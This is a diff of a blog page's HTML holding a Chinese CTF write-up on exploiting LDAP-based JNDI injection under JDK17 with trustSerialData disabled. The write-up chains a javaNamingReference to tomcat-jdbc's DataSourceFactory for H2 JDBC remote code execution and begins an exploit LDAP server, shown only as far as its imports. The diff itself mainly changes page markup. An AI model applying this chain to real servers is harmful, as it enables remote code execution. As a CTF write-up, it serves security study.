@@ -1,39 +1,87 @@
 <!DOCTYPE html>
-<html lang="zh">
+<html lang="zh-CN">
 <head>
     <meta charset="UTF-8">
     <meta http-equiv="X-UA-Compatible" content="IE=edge">
     <meta name="renderer" content="webkit">
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5">
     <meta name="google-site-verification" content="TZE0rZyIqLl10trYu3BWBWa1Vmz6HFwhb2OcNEK4u-s" />
-     <link rel="shortcut icon" href= /img/favicon1.ico >
-    <title>
-        Squirt1e&#39;s blog
-    </title>
-    <meta name="description" content= 欢迎访问！ >
-    <meta name="keywords" content= Blog,Squirt1e >
-    
-<link rel="stylesheet" href="/libs/highlight/styles/monokai-sublime.css">
-
+    <link rel="shortcut icon" href="/img/favicon1.ico">
+    <title>从ezldap看受限的高版本jdk环境下jndi攻击之ldap利用思路 | Squirt1e&#39;s blog</title>
+    <meta name="description" content="欢迎访问！">
+    <meta name="keywords" content="Blog,Squirt1e">
+    <script>
+      (function () {
+        try {
+          var saved = localStorage.getItem('style');
+          var def = 'black';
+          if ((saved || def) === 'white') {
+            document.documentElement.classList.add('light-mode');
+          }
+        } catch (e) {}
+      })();
+    </script>
     
 <link rel="stylesheet" href="/libs/font-awesome/css/font-awesome.min.css">
 
     
+<link rel="stylesheet" href="/css/prism-tomorrow.css">
+
+    
+<link rel="stylesheet" href="/css/prism-line-numbers.css">
+
+    
 <link rel="stylesheet" href="/css/style.css">
 
-<meta name="generator" content="Hexo 6.3.0"><link rel="stylesheet" href="/css/prism-tomorrow.css" type="text/css">
-<link rel="stylesheet" href="/css/prism-line-numbers.css" type="text/css"></head>
+<meta name="generator" content="Hexo 7.3.0"></head>
+
 <body id="bodyx">
-    <div class="hd posts">
-    <a href="/index.html"><i class="fa fa-home
- replay-btn" aria-hidden="true"></i></a>
-    <div class="post-title">
-        <p>
-            从ezldap看受限的高版本jdk环境下jndi攻击之ldap利用思路
-        </p>
-        <hr>
+    
+    <div id="reading-progress" aria-hidden="true"></div>
+    
+    <main class="site-main">
+        <div class="hd posts">
+    <div class="post-topbar">
+        <a href="/" class="replay-btn" title="返回首页" aria-label="返回首页">
+            <i class="fa fa-home" aria-hidden="true"></i>
+        </a>
     </div>
-    <div class="post-content">
+
+    <header class="post-title">
+        <h1>从ezldap看受限的高版本jdk环境下jndi攻击之ldap利用思路</h1>
+        
+        <div class="post-meta">
+            <span class="meta-item">
+                <i class="fa fa-calendar-o" aria-hidden="true"></i>
+                <time datetime="2024-05-29T04:00:00.000Z">2024-05-29</time>
+            </span>
+            
+                <span class="meta-sep">·</span>
+                <span class="meta-item meta-cats">
+                    <i class="fa fa-folder-o" aria-hidden="true"></i>
+                    
+                        <a class="meta-pill" href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/">安全研究</a>
+                    
+                </span>
+            
+            
+                <span class="meta-sep">·</span>
+                <span class="meta-item meta-tags">
+                    
+                        <a class="meta-tag" href="/tags/CTF/">#CTF</a>
+                    
+                        <a class="meta-tag" href="/tags/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98/">#漏洞挖掘</a>
+                    
+                        <a class="meta-tag" href="/tags/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/">#安全研究</a>
+                    
+                </span>
+            
+        </div>
+        
+        <hr>
+    </header>
+
+    <article class="post-content">
         <blockquote>
 <p>文章首发于先知社区，<a target="_blank" rel="noopener" href="https://xz.aliyun.com/t/14666">传送门</a>。</p>
 </blockquote>
@@ -43,15 +91,15 @@
 <h4 id="分析"><a href="#分析" class="headerlink" title="分析"></a>分析</h4><p>开局给了个<code>actuator</code>未授权访问。</p>
 <p><a target="_blank" rel="noopener" href="http://116.198.74.135:31157/actuator">http://116.198.74.135:31157/actuator</a></p>
 <p>真正有用的应该是下面四个端点：</p>
-<pre><code>/actuator/env
-/actuator/heapdump
-/actuator/configprops
-/actuator/mappings
-</code></pre>
+<pre class="line-numbers language-none"><code class="language-none">&#x2F;actuator&#x2F;env
+&#x2F;actuator&#x2F;heapdump
+&#x2F;actuator&#x2F;configprops
+&#x2F;actuator&#x2F;mappings<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>最有用的还是<code>heapdump</code>，通过<code>MAT</code>简单分析可知目标版本是<code>jdk17</code>。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/5e7dc27eae79ee5d160d4ae17aeaf1f.png" alt="5e7dc27eae79ee5d160d4ae17aeaf1f"></p>
 <p>通过<code>heapdump_tool</code>筛选用到的依赖。</p>
-<pre><code>byte-buddy-1.12.23.jar
+<pre class="line-numbers language-none"><code class="language-none">byte-buddy-1.12.23.jar
 antlr-2.7.7.jar
 h2-2.1.214.jar
 classmate-1.5.1.jar
@@ -92,44 +140,44 @@ jackson-module-parameter-names-2.13.5.jar
 tomcat-embed-el-9.0.83.jar
 jakarta.transaction-api-1.3.3.jar
 istack-commons-runtime-3.0.12.jar
-jakarta.xml.bind-api-2.3.3.jar
-</code></pre>
+jakarta.xml.bind-api-2.3.3.jar<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>看到有<code>tomcat-jdbc-9.0.83.jar</code>以及<code>h2-2.1.214.jar</code>就应该能猜到这题大概率是要打<code>h2 jdbc RCE</code>了。</p>
 <p>而通过分析<code>/actuator/mappings</code>可知有两个路由：</p>
-<pre><code>/source_tr15d0
-/lookup
-</code></pre>
+<pre class="line-numbers language-none"><code class="language-none">&#x2F;source_tr15d0
+&#x2F;lookup<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span></span></code></pre>
+
 <p>访问<code>/source_tr15d0</code>拿到<code>lookup</code>源码。</p>
-<pre class="line-numbers language-java"><code class="language-java"><span class="token annotation punctuation">@GetMapping</span><span class="token punctuation">(</span><span class="token string">"/lookup"</span><span class="token punctuation">)</span> <span class="token keyword">public</span> String <span class="token function">lookup</span><span class="token punctuation">(</span>String path<span class="token punctuation">)</span> <span class="token punctuation">{</span> 
-    <span class="token keyword">try</span> <span class="token punctuation">{</span> 
-        String url <span class="token operator">=</span> <span class="token string">"ldap://"</span> <span class="token operator">+</span> path<span class="token punctuation">;</span> 
-        InitialContext initialContext <span class="token operator">=</span> <span class="token keyword">new</span> <span class="token class-name">InitialContext</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span> 
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token annotation punctuation">@GetMapping</span><span class="token punctuation">(</span><span class="token string">"/lookup"</span><span class="token punctuation">)</span> <span class="token keyword">public</span> <span class="token class-name">String</span> <span class="token function">lookup</span><span class="token punctuation">(</span><span class="token class-name">String</span> path<span class="token punctuation">)</span> <span class="token punctuation">&#123;</span> 
+    <span class="token keyword">try</span> <span class="token punctuation">&#123;</span> 
+        <span class="token class-name">String</span> url <span class="token operator">=</span> <span class="token string">"ldap://"</span> <span class="token operator">+</span> path<span class="token punctuation">;</span> 
+        <span class="token class-name">InitialContext</span> initialContext <span class="token operator">=</span> <span class="token keyword">new</span> <span class="token class-name">InitialContext</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span> 
         initialContext<span class="token punctuation">.</span><span class="token function">lookup</span><span class="token punctuation">(</span>url<span class="token punctuation">)</span><span class="token punctuation">;</span> 
         <span class="token keyword">return</span> <span class="token string">"ok"</span><span class="token punctuation">;</span> 
-        <span class="token punctuation">}</span><span class="token keyword">catch</span> <span class="token punctuation">(</span><span class="token class-name">NamingException</span> e<span class="token punctuation">)</span><span class="token punctuation">{</span> 
+        <span class="token punctuation">&#125;</span><span class="token keyword">catch</span> <span class="token punctuation">(</span><span class="token class-name">NamingException</span> e<span class="token punctuation">)</span><span class="token punctuation">&#123;</span> 
             <span class="token keyword">return</span> <span class="token string">"failed"</span><span class="token punctuation">;</span> 
-        <span class="token punctuation">}</span> 
-<span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+        <span class="token punctuation">&#125;</span> 
+<span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>限制了只能<code>ldap</code>注入。而分析<code>actuator/env</code>可知设置了<code>truestSerialData</code>为<code>false</code>，这点后面分析会讲。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716782395965.jpg" alt="1716782395965"></p>
 <h4 id="测试环境搭建"><a href="#测试环境搭建" class="headerlink" title="测试环境搭建"></a>测试环境搭建</h4><p>主要就是要有个<code>tomcat-jdbc</code>和<code>h2</code>。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716782963736.png" alt="1716782963736"></p>
 <p><code>jdk</code>设置为<code>17.0.8</code>，版本差不多就行。</p>
 <p>然后还要设置<code>com.sun.jndi.ldap.object.trustSerialData</code>为<code>false</code>。</p>
-<pre class="line-numbers language-java"><code class="language-java"><span class="token keyword">import</span> javax<span class="token punctuation">.</span>naming<span class="token punctuation">.</span>InitialContext<span class="token punctuation">;</span>
-<span class="token comment" spellcheck="true">//import com.sun.jndi.ldap.Obj;</span>
-<span class="token keyword">import</span> org<span class="token punctuation">.</span>h2<span class="token punctuation">.</span>Driver<span class="token punctuation">;</span>
-<span class="token keyword">public</span> <span class="token keyword">class</span> <span class="token class-name">Test</span> <span class="token punctuation">{</span>
-    <span class="token keyword">public</span> <span class="token keyword">static</span> <span class="token keyword">void</span> <span class="token function">main</span><span class="token punctuation">(</span>String<span class="token punctuation">[</span><span class="token punctuation">]</span> args<span class="token punctuation">)</span> <span class="token keyword">throws</span> Exception <span class="token punctuation">{</span>
-        System<span class="token punctuation">.</span><span class="token function">setProperty</span><span class="token punctuation">(</span><span class="token string">"com.sun.jndi.ldap.object.trustSerialData"</span><span class="token punctuation">,</span> <span class="token string">"false"</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
-        InitialContext initialContext <span class="token operator">=</span> <span class="token keyword">new</span> <span class="token class-name">InitialContext</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
-        String path  <span class="token operator">=</span> <span class="token string">"127.0.0.1:1389/Tom"</span><span class="token punctuation">;</span>
-        String url <span class="token operator">=</span> <span class="token string">"ldap://"</span> <span class="token operator">+</span> path<span class="token punctuation">;</span>
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token keyword">import</span> <span class="token import"><span class="token namespace">javax<span class="token punctuation">.</span>naming<span class="token punctuation">.</span></span><span class="token class-name">InitialContext</span></span><span class="token punctuation">;</span>
+<span class="token comment">//import com.sun.jndi.ldap.Obj;</span>
+<span class="token keyword">import</span> <span class="token import"><span class="token namespace">org<span class="token punctuation">.</span>h2<span class="token punctuation">.</span></span><span class="token class-name">Driver</span></span><span class="token punctuation">;</span>
+<span class="token keyword">public</span> <span class="token keyword">class</span> <span class="token class-name">Test</span> <span class="token punctuation">&#123;</span>
+    <span class="token keyword">public</span> <span class="token keyword">static</span> <span class="token keyword">void</span> <span class="token function">main</span><span class="token punctuation">(</span><span class="token class-name">String</span><span class="token punctuation">[</span><span class="token punctuation">]</span> args<span class="token punctuation">)</span> <span class="token keyword">throws</span> <span class="token class-name">Exception</span> <span class="token punctuation">&#123;</span>
+        <span class="token class-name">System</span><span class="token punctuation">.</span><span class="token function">setProperty</span><span class="token punctuation">(</span><span class="token string">"com.sun.jndi.ldap.object.trustSerialData"</span><span class="token punctuation">,</span> <span class="token string">"false"</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+        <span class="token class-name">InitialContext</span> initialContext <span class="token operator">=</span> <span class="token keyword">new</span> <span class="token class-name">InitialContext</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+        <span class="token class-name">String</span> path  <span class="token operator">=</span> <span class="token string">"127.0.0.1:1389/Tom"</span><span class="token punctuation">;</span>
+        <span class="token class-name">String</span> url <span class="token operator">=</span> <span class="token string">"ldap://"</span> <span class="token operator">+</span> path<span class="token punctuation">;</span>
         initialContext<span class="token punctuation">.</span><span class="token function">lookup</span><span class="token punctuation">(</span>url<span class="token punctuation">)</span><span class="token punctuation">;</span>
-    <span class="token punctuation">}</span>
-<span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+    <span class="token punctuation">&#125;</span>
+<span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p><code>server</code>的话就先用<code>JNDI-Injection-Exploit-Plus-2.4-SNAPSHOT-all.jar</code>看看到底什么情况。</p>
 <h4 id="解题-调试"><a href="#解题-调试" class="headerlink" title="解题+调试"></a>解题+调试</h4><p>客户端中的<code>path</code>设置成<code>yourvpsip:1389/deserialURLDNS</code>，开调！</p>
 <p>前面的协议解析不用细看，没什么可利用的。定位到<code>com.sun.jndi.ldap.LdapCtx#c_lookup</code>。</p>
@@ -147,10 +195,10 @@ jakarta.xml.bind-api-2.3.3.jar
 <p>但是在这之前会通过<code>VersionHelper.*isSerialDataAllowed*()</code>进行校验。直接抛出异常。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716785235961.png" alt="1716785235961"></p>
 <p><code>isSerialDataAllowed</code>直接返回<code>trustSerialData</code>。</p>
-<pre class="line-numbers language-java"><code class="language-java"><span class="token keyword">public</span> <span class="token keyword">static</span> <span class="token keyword">boolean</span> <span class="token function">isSerialDataAllowed</span><span class="token punctuation">(</span><span class="token punctuation">)</span> <span class="token punctuation">{</span>
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token keyword">public</span> <span class="token keyword">static</span> <span class="token keyword">boolean</span> <span class="token function">isSerialDataAllowed</span><span class="token punctuation">(</span><span class="token punctuation">)</span> <span class="token punctuation">&#123;</span>
     <span class="token keyword">return</span> trustSerialData<span class="token punctuation">;</span>
-<span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span></span></code></pre>
+<span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span></span></code></pre>
+
 <p>而在<code>static</code>段中看到<code>jdk17</code>默认<code>com.sun.jndi.ldap.object.trustSerialData</code>为<code>true</code>，而由于这道题设置了<code>trustSerialData</code>为<code>false</code>，所以此条反序列化不通。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716785314234.png" alt="1716785314234"></p>
 <p>多提一嘴，在<code>jdk20+</code>版本中<code>com.sun.jndi.ldap.object.trustSerialData</code>默认为<code>false</code>。</p>
@@ -158,20 +206,20 @@ jakarta.xml.bind-api-2.3.3.jar
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716785452107.png" alt="1716785452107"></p>
 <p>反序列化这条路走不通，再看看其它的路。</p>
 <p><code>JAVA_ATTRIBUTES[REMOTE_LOC]</code>为<code>javaRemoteLocation</code>。</p>
-<pre class="line-numbers language-java"><code class="language-java"><span class="token keyword">else</span> <span class="token keyword">if</span> <span class="token punctuation">(</span><span class="token punctuation">(</span>attr <span class="token operator">=</span> attrs<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span>JAVA_ATTRIBUTES<span class="token punctuation">[</span>REMOTE_LOC<span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">!=</span> null<span class="token punctuation">)</span> <span class="token punctuation">{</span>
-                <span class="token comment" spellcheck="true">// For backward compatibility only</span>
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token keyword">else</span> <span class="token keyword">if</span> <span class="token punctuation">(</span><span class="token punctuation">(</span>attr <span class="token operator">=</span> attrs<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span><span class="token constant">JAVA_ATTRIBUTES</span><span class="token punctuation">[</span><span class="token constant">REMOTE_LOC</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">!=</span> <span class="token keyword">null</span><span class="token punctuation">)</span> <span class="token punctuation">&#123;</span>
+                <span class="token comment">// For backward compatibility only</span>
                 <span class="token keyword">return</span> <span class="token function">decodeRmiObject</span><span class="token punctuation">(</span>
-                    <span class="token punctuation">(</span>String<span class="token punctuation">)</span>attrs<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span>JAVA_ATTRIBUTES<span class="token punctuation">[</span>CLASSNAME<span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span>
-                    <span class="token punctuation">(</span>String<span class="token punctuation">)</span>attr<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span> codebases<span class="token punctuation">)</span><span class="token punctuation">;</span>
-            <span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+                    <span class="token punctuation">(</span><span class="token class-name">String</span><span class="token punctuation">)</span>attrs<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span><span class="token constant">JAVA_ATTRIBUTES</span><span class="token punctuation">[</span><span class="token constant">CLASSNAME</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span>
+                    <span class="token punctuation">(</span><span class="token class-name">String</span><span class="token punctuation">)</span>attr<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span> codebases<span class="token punctuation">)</span><span class="token punctuation">;</span>
+            <span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>如果<code>attrs</code>有<code>javaRemoteLocation</code>会调用<code>decodeRmiObject</code>。</p>
 <p>而这个方法只给<code>Reference</code>塞进去<code>javaClassName</code>，<code>javaRemoteLocation</code>。我们的目的是打本地工厂类，最起码需要塞进去<code>javaFactory</code>这个属性，所以这条路（大概肯定）没法利用。</p>
-<pre class="line-numbers language-java"><code class="language-java">    <span class="token keyword">private</span> <span class="token keyword">static</span> Object <span class="token function">decodeRmiObject</span><span class="token punctuation">(</span>String className<span class="token punctuation">,</span>
-        String rmiName<span class="token punctuation">,</span> String<span class="token punctuation">[</span><span class="token punctuation">]</span> codebases<span class="token punctuation">)</span> <span class="token keyword">throws</span> NamingException <span class="token punctuation">{</span>
-            <span class="token keyword">return</span> <span class="token keyword">new</span> <span class="token class-name">Reference</span><span class="token punctuation">(</span>className<span class="token punctuation">,</span> <span class="token keyword">new</span> <span class="token class-name">StringRefAddr</span><span class="token punctuation">(</span><span class="token string">"URL"</span><span class="token punctuation">,</span> rmiName<span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
-    <span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span></span></code></pre>
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token keyword">private</span> <span class="token keyword">static</span> <span class="token class-name">Object</span> <span class="token function">decodeRmiObject</span><span class="token punctuation">(</span><span class="token class-name">String</span> className<span class="token punctuation">,</span>
+    <span class="token class-name">String</span> rmiName<span class="token punctuation">,</span> <span class="token class-name">String</span><span class="token punctuation">[</span><span class="token punctuation">]</span> codebases<span class="token punctuation">)</span> <span class="token keyword">throws</span> <span class="token class-name">NamingException</span> <span class="token punctuation">&#123;</span>
+        <span class="token keyword">return</span> <span class="token keyword">new</span> <span class="token class-name">Reference</span><span class="token punctuation">(</span>className<span class="token punctuation">,</span> <span class="token keyword">new</span> <span class="token class-name">StringRefAddr</span><span class="token punctuation">(</span><span class="token string">"URL"</span><span class="token punctuation">,</span> rmiName<span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>除此之外， 下面还有一条路会调用到<code>*decodeReference*</code>方法，<code>*JAVA_ATTRIBUTES*[*OBJECT_CLASS*]</code>是<code>objectClass</code></p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716785969458.png" alt="1716785969458"></p>
 <p>如果满足<code>attrs[&quot;objectClass&quot;]==JAVA_OBJECT_CLASSES[REF_OBJECT]</code>，即<code>attrs[&quot;objectClass&quot;]==&quot;javaNamingReference&quot;</code>则会进入<code>decodeReference</code>方法，这个方法逻辑写的有一大坨不太好直接看懂，所以先调进去看看是什么处理逻辑。</p>
@@ -181,7 +229,7 @@ jakarta.xml.bind-api-2.3.3.jar
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716787255939.png" alt="1716787255939"></p>
 <p>成功进入<code>decodeReference</code>。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716787565949.png" alt="1716787565949"></p>
-<p>可以看到会<code>new Reference(className, factory,     (codebases != null? codebases[0] : null));</code>实例化带工厂类以及类名的<code>Reference</code>。</p>
+<p>可以看到会<code>new Reference(className, factory, (codebases != null? codebases[0] : null));</code>实例化带工厂类以及类名的<code>Reference</code>。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716787637768.jpg" alt="1716787637768"></p>
 <p>服务端这么写，因为远程有<code>tomcat-jdbc</code>直接打<code>org.apache.tomcat.jdbc.pool.DataSourceFactory</code>。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716787741570.png" alt="1716787741570"></p>
@@ -192,15 +240,15 @@ jakarta.xml.bind-api-2.3.3.jar
 <p>最终走到<code>DataSourceFactory</code>进而触发<code>jdbc</code>连接，但<code>properties</code>是空的，所以打不了。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716788180452.png" alt="1716788180452"></p>
 <p>而<code>properties</code>是从<code>reference</code>中拿来的。</p>
-<pre class="line-numbers language-java"><code class="language-java"><span class="token keyword">for</span><span class="token punctuation">(</span><span class="token keyword">int</span> i <span class="token operator">=</span> <span class="token number">0</span><span class="token punctuation">;</span> i <span class="token operator">&lt;</span> ALL_PROPERTIES<span class="token punctuation">.</span>length<span class="token punctuation">;</span> <span class="token operator">++</span>i<span class="token punctuation">)</span> <span class="token punctuation">{</span>
-    String propertyName <span class="token operator">=</span> ALL_PROPERTIES<span class="token punctuation">[</span>i<span class="token punctuation">]</span><span class="token punctuation">;</span>
-    RefAddr ra <span class="token operator">=</span> ref<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span>propertyName<span class="token punctuation">)</span><span class="token punctuation">;</span>
-    <span class="token keyword">if</span> <span class="token punctuation">(</span>ra <span class="token operator">!=</span> null<span class="token punctuation">)</span> <span class="token punctuation">{</span>
-        String propertyValue <span class="token operator">=</span> ra<span class="token punctuation">.</span><span class="token function">getContent</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token function">toString</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token keyword">for</span><span class="token punctuation">(</span><span class="token keyword">int</span> i <span class="token operator">=</span> <span class="token number">0</span><span class="token punctuation">;</span> i <span class="token operator">&lt;</span> <span class="token constant">ALL_PROPERTIES</span><span class="token punctuation">.</span>length<span class="token punctuation">;</span> <span class="token operator">++</span>i<span class="token punctuation">)</span> <span class="token punctuation">&#123;</span>
+    <span class="token class-name">String</span> propertyName <span class="token operator">=</span> <span class="token constant">ALL_PROPERTIES</span><span class="token punctuation">[</span>i<span class="token punctuation">]</span><span class="token punctuation">;</span>
+    <span class="token class-name">RefAddr</span> ra <span class="token operator">=</span> ref<span class="token punctuation">.</span><span class="token function">get</span><span class="token punctuation">(</span>propertyName<span class="token punctuation">)</span><span class="token punctuation">;</span>
+    <span class="token keyword">if</span> <span class="token punctuation">(</span>ra <span class="token operator">!=</span> <span class="token keyword">null</span><span class="token punctuation">)</span> <span class="token punctuation">&#123;</span>
+        <span class="token class-name">String</span> propertyValue <span class="token operator">=</span> ra<span class="token punctuation">.</span><span class="token function">getContent</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token function">toString</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
         properties<span class="token punctuation">.</span><span class="token function">setProperty</span><span class="token punctuation">(</span>propertyName<span class="token punctuation">,</span> propertyValue<span class="token punctuation">)</span><span class="token punctuation">;</span>
-    <span class="token punctuation">}</span>
-<span class="token punctuation">}</span>
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+    <span class="token punctuation">&#125;</span>
+<span class="token punctuation">&#125;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>所以还是要看<code>decodeReference</code>那一坨逻辑。</p>
 <p>回到<code>decodeReference</code>，在得到<code>reference</code>之后，会处理<code>javaRerenceAddress</code>。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716788404308.png" alt="1716788404308"></p>
@@ -218,129 +266,139 @@ jakarta.xml.bind-api-2.3.3.jar
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/1716789327933.png" alt="1716789327933"></p>
 <p>后面就是打<code>h2jdbc</code>了，<code>java15</code>之后没有<code>nashorn</code>，所以通过<code>javac</code>执行代码。</p>
 <h4 id="exp"><a href="#exp" class="headerlink" title="exp"></a>exp</h4><p>综上分析，最终<code>ldapserver</code>应该写成如下形式（分隔符选个自己喜欢的<code>/</code>）：</p>
-<pre class="line-numbers language-java"><code class="language-java"><span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span>InMemoryDirectoryServer<span class="token punctuation">;</span>
-<span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span>InMemoryDirectoryServerConfig<span class="token punctuation">;</span>
-<span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span>InMemoryListenerConfig<span class="token punctuation">;</span>
-<span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span>interceptor<span class="token punctuation">.</span>InMemoryInterceptedSearchResult<span class="token punctuation">;</span>
-<span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span>interceptor<span class="token punctuation">.</span>InMemoryOperationInterceptor<span class="token punctuation">;</span>
-<span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>sdk<span class="token punctuation">.</span>Entry<span class="token punctuation">;</span>
-<span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>sdk<span class="token punctuation">.</span>LDAPResult<span class="token punctuation">;</span>
-<span class="token keyword">import</span> com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>sdk<span class="token punctuation">.</span>ResultCode<span class="token punctuation">;</span>
+<pre class="line-numbers language-java" data-language="java"><code class="language-java"><span class="token keyword">import</span> <span class="token import"><span class="token namespace">com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span></span><span class="token class-name">InMemoryDirectoryServer</span></span><span class="token punctuation">;</span>
+<span class="token keyword">import</span> <span class="token import"><span class="token namespace">com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span></span><span class="token class-name">InMemoryDirectoryServerConfig</span></span><span class="token punctuation">;</span>
+<span class="token keyword">import</span> <span class="token import"><span class="token namespace">com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span></span><span class="token class-name">InMemoryListenerConfig</span></span><span class="token punctuation">;</span>
+<span class="token keyword">import</span> <span class="token import"><span class="token namespace">com<span class="token punctuation">.</span>unboundid<span class="token punctuation">.</span>ldap<span class="token punctuation">.</span>listener<span class="token punctuation">.</span>interceptor<span class="token punctuation">.</span></span><span class="token class-name">InMemoryInterceptedSearchResult</span></span><span class="token punctuation">;</span>
